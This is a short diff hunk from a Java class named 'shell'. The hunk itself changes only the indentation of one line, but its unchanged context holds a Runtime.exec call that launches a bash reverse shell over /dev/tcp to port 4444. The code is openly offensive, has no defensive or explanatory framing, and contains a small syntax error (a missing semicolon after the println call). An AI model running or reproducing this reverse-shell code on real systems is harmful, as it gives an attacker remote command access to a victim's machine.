@@ -4,7 +4,7 @@ public class shell {
         try {
             p = Runtime.getRuntime().exec("bash -c $@|bash 0 echo bash -i >& /dev/tcp/0.0.0.0/4444 0>&1");
             p.waitFor();
-           p.destroy();
+            p.destroy();
         } catch (Exception e) {
             System.out.println("[ERROR]:" + e)
         }
